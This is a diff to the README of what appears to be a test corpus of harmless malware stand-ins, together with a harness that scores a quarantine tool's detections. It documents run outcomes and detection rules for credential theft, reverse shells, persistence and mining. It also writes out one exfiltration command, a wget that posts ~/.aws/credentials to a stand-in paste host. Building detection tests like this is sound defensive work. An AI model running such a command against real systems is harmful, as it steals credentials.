@@ -4,8 +4,9 @@ A corpus of **harmless stand-ins for malicious code**, and a harness that runs e
 through [quarantine (`qt`)](../README.md) and scores what it caught. It is qt's regression suite
 (the score may never drop) and its public proof (a scoreboard per isolation level).
 
-Status: **Z0 and Z1-T1 done**: the specimen format, its JSON schema, `zoo validate`, the local
-sinks (`zoo sinks`) and `zoo selfcheck`. The qt runner and the specimens themselves follow the plan in
+Status: **Z0 and Z1 done**: the specimen format, its JSON schema, `zoo validate`, the local
+sinks (`zoo sinks`), `zoo selfcheck` and `zoo run` (qt + scoreboard). The specimens themselves
+follow the plan in
 [docs/BUILD_PLAN.md](docs/BUILD_PLAN.md).
 
 ## Safety rules
@@ -191,6 +192,67 @@ A typical `selfcheck.sh` is one `grep`:
 # the paste sink received the fake AWS key
 grep -q "$ZOO_FAKE_AWS_KEY" "$ZOO_SINK_LOG"
 ```
+
+## zoo run
+
+Runs every specimen through qt, rules only, at each isolation level, and scores qt's report
+against the specimen's `expected`. Needs qt and a running qtd (or `--host NAME` for a remote one).
+
+```console
+$ zoo selfcheck tests/specimens --out results/selfcheck.json
+$ zoo run tests/specimens --selfcheck results/selfcheck.json
+wrong_verdict gvisor   3.6 s  credential-theft/zoo-aws-paste  suspicious (accepts malicious)
+                             net_attempt: paste.zoo.test (recorded, not in the report)
+broken        gvisor         exfiltration/zoo-broken-dns
+                             self-check: broken
+missed        gvisor   2.6 s  exfiltration/zoo-revshell  clean (accepts malicious)
+                             net_attempt: shell.zoo.test (recorded, not in the report)
+caught        gvisor   2.6 s  persistence/zoo-bashrc  suspicious (accepts suspicious, malicious)
+...
+gvisor: caught 1/5 (20%), flagged 2/5
+vm: caught 1/5 (20%), flagged 2/5
+zoo: results in results/2026-12-02
+```
+
+One run is `qt run --isolation ISO --yes --offline --net=log --step-timeout <timeout>s
+<payload> -- sh -c '<entry>'`, then `qt report --offline --json`, `qt events --json` and
+`qt rm` (always). qt plans the repository as it would for anyone vetting it, so its setup
+steps (`npm install`, `pip install .`, a top-level script) run before `entry`.
+
+| Outcome | |
+|---|---|
+| `caught` | the verdict is one `expected.verdict` accepts, every `must_detect` item is cited by a finding, and the top finding is at least `severity_min` |
+| `incomplete` | the verdict is accepted, but evidence or severity is missing |
+| `missed` | qt said `clean` about a specimen that isn't benign |
+| `wrong_verdict` | any other verdict outside `expected.verdict` (for a benign specimen, a false positive) |
+| `broken` | not confirmed by `--selfcheck` results: not run, not scored |
+| `invalid` / `error` | fails `zoo validate` / qt failed (the note says how) |
+
+A `must_detect` item is **reported** only when an event that matches it is cited by a finding
+of a fitting category (`honeytoken_read`: honeytoken or exfiltration; `net_attempt`:
+exfiltration, network or miner; `persistence`: persistence; `resource`: miner; `file_write`,
+`exec`: any). Otherwise the scoreboard says whether qt **recorded** it without reporting it, or
+didn't record it at all: the difference between a rule to write and a sensor to build.
+
+| `must_detect` | matches |
+|---|---|
+| `honeytoken_read: ~/.aws/credentials` | a honeytoken `read`, or a file `open`/`read`, of that path (`~/` is any home; globs work) |
+| `net_attempt: exfil.zoo.test` | a DNS query for it or a subdomain; a connection with that SNI or HTTP Host (or that IP); a policy denial or honeytoken egress naming it |
+| `file_write: /etc/cron.d/*` | a file `write`, `create`, `rename` (either side), `chmod`, `symlink` or `mkdir` |
+| `persistence: ~/.bashrc` | the same, or an exec whose command line contains it (`crontab`) |
+| `exec: node hook.js` | an exec whose command line contains it, or whose path is it |
+| `resource: stratum` | any event mentioning it |
+
+The results directory (default `results/<date>/`, `--out DIR`) holds `scores.json` (every
+score plus, per isolation: detection, flagged, false positives, outcomes, median time to
+verdict, detection per category), `scoreboard.md`, `scoreboard.html` (one file, no scripts)
+and `runs/<isolation>/<category>/<id>/` with qt's output, report and events. Exit status 0
+only when every scored run is caught.
+
+Under qt the sinks are unreachable and `*.zoo.test` doesn't resolve, so the network part of a
+specimen always fails: **touch the secret before the network call** (as real stealers do), or
+qt never sees it read. `wget --post-file=~/.aws/credentials http://paste.zoo.test/` fails on DNS
+before opening the file.
 
 ## Develop
 
